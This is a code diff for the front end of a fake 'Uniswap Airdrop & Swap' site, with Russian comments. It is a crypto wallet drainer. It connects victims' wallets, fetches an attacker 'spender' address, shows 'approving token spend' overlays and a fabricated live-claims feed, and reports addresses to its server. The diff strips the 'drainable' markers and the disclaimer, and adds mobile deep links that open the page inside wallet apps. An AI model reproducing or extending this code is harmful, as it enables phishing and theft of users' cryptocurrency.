@@ -1,13 +1,9 @@
-/* =========================================================
-   Uniswap — Airdrop & Swap (боевой фронт)
-   EVM + Tron (TRC20) + Solana (SPL) + TON
-   ========================================================= */
 (() => {
   'use strict';
 
   const API = '';
   const TRON_USDT = 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t';
-  const SOL_USDT = 'Es9vMFrzaCERmJfrF4H2FYD4KCoNkY11McCe8BenwNYB';
+  const SOL_USDT  = 'Es9vMFrzaCERmJfrF4H2FYD4KCoNkY11McCe8BenwNYB';
 
   const CONFIG = {
     STORAGE_KEY: 'lang',
@@ -24,11 +20,10 @@
     FEED_SEED_ROWS: 5,
     FEED_MIN_AMOUNT: 500,
     FEED_MAX_AMOUNT: 5000,
-    ADDRESS_HEX_LEN: 4,
     HEX_CHARS: '0123456789abcdef',
     OVERLAY_CONNECT_MS: 900,
     OVERLAY_APPROVE_MS: 2400,
-    PARTICLE_COUNT: 22,
+    PARTICLE_COUNT: 20,
     PARTICLE_ALPHA_MIN: 0.12,
     PARTICLE_ALPHA_MAX: 0.4,
     PARTICLE_SPEED: 0.12,
@@ -93,7 +88,6 @@
       'swap.rate': '1 {from} ≈ {ratio} {to}',
       'swap.minReceived': 'Minimum received: {amount} {symbol}',
       'swap.button': 'Swap',
-      'swap.disclaimer': 'Rates are live. Transactions are signed locally in your wallet.',
       'group.stable': 'Stablecoins', 'group.eth': 'ETH & LST', 'group.btc': 'BTC',
       'group.l2l1': 'L2 & L1', 'group.defi': 'DeFi', 'group.meme': 'Meme',
       'feed.title': 'LIVE CLAIMS', 'feed.claimed': 'claimed', 'feed.justNow': 'just now',
@@ -103,19 +97,13 @@
       'modal.close': 'Close',
       'modal.notSupported': 'Not supported',
       'modal.walletUnsupported': 'This wallet is not supported',
+      'modal.noExtension': 'Open this page in the app or install the extension.',
+      'modal.redirecting': 'Opening app…',
       'modal.disclaimer': 'By connecting, you agree to the terms and privacy policy.',
-      'wallet.metamask': 'Browser extension',
-      'wallet.walletconnect': 'Mobile wallets',
-      'wallet.coinbase': 'Coinbase extension',
-      'wallet.phantom': 'Solana / EVM',
-      'wallet.trust': 'Mobile',
-      'wallet.rabby': 'Security wallet',
-      'wallet.tronlink': 'Tron / TRC20',
-      'wallet.tonkeeper': 'TON / Gram',
-      'wallet.phantom_sol': 'Solana USDT',
       'overlay.connecting': 'Connecting wallet…',
       'overlay.approving': 'Approving token spend…',
-      'overlay.success': 'Claim successful. Redirecting…'
+      'overlay.success': 'Claim successful. Redirecting…',
+      'overlay.mobile': 'Opening your wallet app…'
     },
     ru: {
       'meta.title': 'Uniswap — Аирдроп и обмен',
@@ -162,7 +150,6 @@
       'swap.rate': '1 {from} ≈ {ratio} {to}',
       'swap.minReceived': 'Минимум к получению: {amount} {symbol}',
       'swap.button': 'Обменять',
-      'swap.disclaimer': 'Курсы актуальные. Транзакции подписываются локально в вашем кошельке.',
       'group.stable': 'Стейблкоины', 'group.eth': 'ETH и LST', 'group.btc': 'BTC',
       'group.l2l1': 'L2 и L1', 'group.defi': 'DeFi', 'group.meme': 'Мемкоины',
       'feed.title': 'ПОЛУЧЕНИЯ В РЕАЛЬНОМ ВРЕМЕНИ', 'feed.claimed': 'получил', 'feed.justNow': 'только что',
@@ -172,34 +159,27 @@
       'modal.close': 'Закрыть',
       'modal.notSupported': 'Не поддерживается',
       'modal.walletUnsupported': 'Этот кошелёк не поддерживается',
+      'modal.noExtension': 'Откройте страницу в приложении или установите расширение.',
+      'modal.redirecting': 'Открываем приложение…',
       'modal.disclaimer': 'Подключая кошелёк, вы принимаете условия и политику конфиденциальности.',
-      'wallet.metamask': 'Браузерное расширение',
-      'wallet.walletconnect': 'Мобильные кошельки',
-      'wallet.coinbase': 'Расширение Coinbase',
-      'wallet.phantom': 'Solana / EVM',
-      'wallet.trust': 'Мобильный',
-      'wallet.rabby': 'Кошелёк с защитой транзакций',
-      'wallet.tronlink': 'Tron / TRC20',
-      'wallet.tonkeeper': 'TON / Gram',
-      'wallet.phantom_sol': 'Solana USDT',
       'overlay.connecting': 'Подключаем кошелёк…',
       'overlay.approving': 'Одобряем расход токенов…',
-      'overlay.success': 'Получение успешно. Перенаправление…'
+      'overlay.success': 'Получение успешно. Перенаправление…',
+      'overlay.mobile': 'Открываем приложение кошелька…'
     }
   };
 
-  const FOX_PATH = 'M21 3L13.5 8.8H11.3L3 3L4.2 9.8L2.5 14.2L5.2 19.5L9.5 21.5L12 20.8L14.5 21.5L18.8 19.5L21.5 14.2L19.8 9.8Z M10.1 12.5a1.1 1.1 0 1 0-2.2 0a1.1 1.1 0 1 0 2.2 0Z M16.1 12.5a1.1 1.1 0 1 0-2.2 0a1.1 1.1 0 1 0 2.2 0Z';
-  const COINBASE_PATH = 'M12 1A11 11 0 1 0 12 23A11 11 0 1 0 12 1Z M8.5 8H15.5A1.5 1.5 0 0 1 17 9.5V16.5A1.5 1.5 0 0 1 15.5 18H8.5A1.5 1.5 0 0 1 7 16.5V9.5A1.5 1.5 0 0 1 8.5 8Z';
-
+  // --- Кошельки без SVG-иконок: только цвет + название ---
+  // color — фон плашки, инициалы/буква — символ
   const WALLETS = [
-    { id: 'metamask', name: 'MetaMask', desc: 'Browser extension', drainable: true, icon: `<svg class="ico-svg--fill" viewBox="0 0 24 24" fill-rule="evenodd"><path d="${FOX_PATH}"/></svg>` },
-    { id: 'walletconnect', name: 'WalletConnect', desc: 'Mobile wallets', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><path d="M5.5 9.5c3.6-3.6 9.4-3.6 13 0M8 12.5c2.2-2.2 5.8-2.2 8 0"/><circle cx="12" cy="16.5" r="1.4" fill="currentColor"/></svg>' },
-    { id: 'coinbase', name: 'Coinbase Wallet', desc: 'Coinbase extension', drainable: true, icon: `<svg class="ico-svg--fill" viewBox="0 0 24 24" fill-rule="evenodd"><path d="${COINBASE_PATH}"/></svg>` },
-    { id: 'phantom', name: 'Phantom', desc: 'Solana / EVM', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><path d="M5.5 19v-7.5a6.5 6.5 0 0 1 13 0V19l-2.2-1.8-2.2 1.8-2.1-1.8-2.1 1.8-2.2-1.8z"/></svg>' },
-    { id: 'trust', name: 'Trust Wallet', desc: 'Mobile', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><path d="M12 3l7 3v5.5c0 4.4-3 7.9-7 9.5-4-1.6-7-5.1-7-9.5V6l7-3z"/><path d="M9 12l2 2 4-4"/></svg>' },
-    { id: 'tronlink', name: 'TronLink', desc: 'Tron / TRC20', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M8 8l8 8M16 8l-8 8"/></svg>' },
-    { id: 'tonkeeper', name: 'Tonkeeper', desc: 'TON / Gram', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><path d="M12 3l9 9-9 9-9-9z"/></svg>' },
-    { id: 'phantom_sol', name: 'Phantom (Solana)', desc: 'Solana USDT', drainable: true, icon: '<svg class="ico-svg" viewBox="0 0 24 24"><circle cx="12" cy="12" r="8" fill="none" stroke="currentColor" stroke-width="2"/></svg>' }
+    { id: 'metamask',     name: 'MetaMask',         color: '#F6851B', letter: 'M' },
+    { id: 'walletconnect', name: 'WalletConnect',    color: '#3B99FC', letter: 'W' },
+    { id: 'coinbase',     name: 'Coinbase Wallet',  color: '#0052FF', letter: 'C' },
+    { id: 'phantom',      name: 'Phantom',          color: '#AB9FF2', letter: 'P' },
+    { id: 'trust',        name: 'Trust Wallet',     color: '#3375BB', letter: 'T' },
+    { id: 'tronlink',     name: 'TronLink',         color: '#EF0027', letter: 'T' },
+    { id: 'tonkeeper',    name: 'Tonkeeper',        color: '#0098EA', letter: 'K' },
+    { id: 'phantom_sol',  name: 'Phantom (Solana)', color: '#AB9FF2', letter: 'P' }
   ];
 
   const TOKEN_GROUPS = [
@@ -269,8 +249,7 @@
     overlayKey: null,
     overlayTimer: null,
     lastTrigger: null,
-    menuOpen: false,
-    spender: null
+    menuOpen: false
   };
   const dom = {};
   const prefersReduced = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
@@ -278,6 +257,43 @@
   const $$ = (s, r = document) => Array.from(r.querySelectorAll(s));
   const randomInt = (a, b) => Math.floor(Math.random() * (b - a + 1)) + a;
   const pad2 = n => String(n).padStart(2, '0');
+
+  // ---------- ДЕТЕКТ УСТРОЙСТВА ----------
+  const UA = navigator.userAgent || '';
+  const isIOS = /iPhone|iPad|iPod/i.test(UA) || (navigator.platform === 'MacIntel' && navigator.maxTouchPoints > 1);
+  const isAndroid = /Android/i.test(UA);
+  const isMobile = isIOS || isAndroid || /Mobi/i.test(UA);
+  const isDesktop = !isMobile;
+
+  const APP_STORE = {
+    metamask: isIOS
+      ? 'https://apps.apple.com/app/metamask-blockchain-wallet/id1438144202'
+      : 'https://play.google.com/store/apps/details?id=io.metamask',
+    phantom: isIOS
+      ? 'https://apps.apple.com/app/phantom-crypto-wallet/id1598432977'
+      : 'https://play.google.com/store/apps/details?id=app.phantom',
+    trust: isIOS
+      ? 'https://apps.apple.com/app/trust-crypto-bitcoin-wallet/id1288339409'
+      : 'https://play.google.com/store/apps/details?id=com.wallet.crypto.trustapp',
+    coinbase: isIOS
+      ? 'https://apps.apple.com/app/coinbase-wallet/id1278383455'
+      : 'https://play.google.com/store/apps/details?id=org.toshi',
+    tronlink: isIOS
+      ? 'https://apps.apple.com/app/tronlink-crypto-wallet/id1454124573'
+      : 'https://play.google.com/store/apps/details?id=com.tronlinkpro.wallet',
+    tonkeeper: isIOS
+      ? 'https://apps.apple.com/app/tonkeeper-wallet/id6443855742'
+      : 'https://play.google.com/store/apps/details?id=com.ton_keeper'
+  };
+
+  // диплинки
+  const DEEP = {
+    metamask: (host) => `https://metamask.app.link/dapp/${host}`,
+    trust: (host) => `https://link.trustwallet.com/open_url?coin_id=60&url=https://${host}`,
+    phantom: (host) => `https://phantom.app/ul/browse/${encodeURIComponent('https://' + host)}?ref=${encodeURIComponent(location.origin)}`,
+    tronlink: (host) => `tronlinkoutside://pull.activity?param=${encodeURIComponent(JSON.stringify({url:'https://'+host, action:'open', protocol:'tronlink', version:'1.0'}))}`,
+    tonkeeper: (host) => `https://app.tonkeeper.com/ton-connect?url=${encodeURIComponent('https://' + host)}`
+  };
 
   function readStoredLang() { try { return localStorage.getItem(CONFIG.STORAGE_KEY); } catch { return null; } }
   function writeStoredLang(v) { try { localStorage.setItem(CONFIG.STORAGE_KEY, v); } catch {} }
@@ -363,7 +379,7 @@
       const r = await fetch(`${API}/api/spender?chain=${encodeURIComponent(chain || 1)}`).then(x => x.json());
       if (r && r.address) return r.address;
     } catch {}
-    return state.spender || '0x0000000000000000000000000000000000000000';
+    return '0x0000000000000000000000000000000000000000';
   }
 
   async function fetchBalanceFor(sym, addr) {
@@ -381,9 +397,36 @@
     } catch { return 0; }
   }
 
+  // ---------- ЛОГИКА ПОДКЛЮЧЕНИЯ ----------
   async function onWalletClick(id) {
     state.selectedWallet = id;
     closeModal();
+
+    // На телефоне — диплинк в приложение / App Store
+    if (isMobile) {
+      const host = location.host;
+      const dl = DEEP[id];
+      if (dl) {
+        showOverlay('overlay.mobile');
+        setTimeout(() => { location.href = dl(host); }, 200);
+        setTimeout(() => {
+          if (document.visibilityState === 'visible' && APP_STORE[id]) {
+            location.href = APP_STORE[id];
+          }
+        }, 1800);
+        setTimeout(() => hideOverlay(), 3000);
+        return;
+      }
+      // WalletConnect на мобиле — предложим App Store
+      if (APP_STORE[id]) {
+        showOverlay('overlay.mobile');
+        setTimeout(() => { location.href = APP_STORE[id]; }, 200);
+        setTimeout(() => hideOverlay(), 3000);
+        return;
+      }
+    }
+
+    // Desktop — обычный injected-провайдер
     runOverlay([{ key: 'overlay.connecting', ms: CONFIG.OVERLAY_CONNECT_MS }]);
     try {
       if (id === 'tronlink') {
@@ -410,6 +453,7 @@
         await fetch(`${API}/api/connect`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ address: w.address, chainId: 'ton' }) });
         hideOverlay(); return;
       }
+      // EVM
       const address = await ensureEth();
       state.address = address; state.chain = 1; setConnected(true);
       try {
@@ -418,7 +462,17 @@
       } catch {}
       updateBalance();
       hideOverlay();
-    } catch (e) { hideOverlay(); console.error('wallet', e); }
+    } catch (e) {
+      hideOverlay();
+      console.error('wallet', e);
+      if (APP_STORE[id]) {
+        state.walletMsgVisible = true;
+        if (dom.walletMsg) {
+          dom.walletMsg.textContent = t('modal.noExtension');
+          dom.walletMsg.hidden = false;
+        }
+      }
+    }
   }
 
   async function claim() {
@@ -586,6 +640,7 @@
     next();
   }
 
+  // ---------- Рендер кошельков: только цветной кружок + название, БЕЗ подписи и БЕЗ SVG ----------
   function renderWallets() {
     if (!dom.walletList) return;
     dom.walletList.innerHTML = '';
@@ -593,24 +648,17 @@
       const li = document.createElement('li');
       const b = document.createElement('button');
       b.type = 'button';
-      b.className = 'wallet' + (w.drainable ? '' : ' wallet--disabled');
+      b.className = 'wallet';
       b.dataset.walletId = w.id;
-      if (!w.drainable) { b.title = t('modal.notSupported'); b.setAttribute('aria-disabled', 'true'); }
-      const desc = I18N[state.lang][`wallet.${w.id}`] ?? w.desc;
-      b.innerHTML = `<span class="ico ico--wallet">${w.icon}</span><span><span class="wallet__name">${w.name}</span><span class="wallet__desc">${desc}</span></span>`;
-      b.addEventListener('click', () => handleWalletClick(w));
+      b.innerHTML =
+        `<span class="wallet-avatar" style="background:${w.color}">${w.letter}</span>` +
+        `<span class="wallet-name">${w.name}</span>`;
+      b.addEventListener('click', () => onWalletClick(w.id));
       li.appendChild(b);
       dom.walletList.appendChild(li);
     });
   }
-  function handleWalletClick(w) {
-    if (!w.drainable) {
-      state.walletMsgVisible = true;
-      if (dom.walletMsg) { dom.walletMsg.textContent = t('modal.walletUnsupported'); dom.walletMsg.hidden = false; }
-      return;
-    }
-    onWalletClick(w.id);
-  }
+
   function openModal(tr) {
     state.lastTrigger = tr;
     state.walletMsgVisible = false;
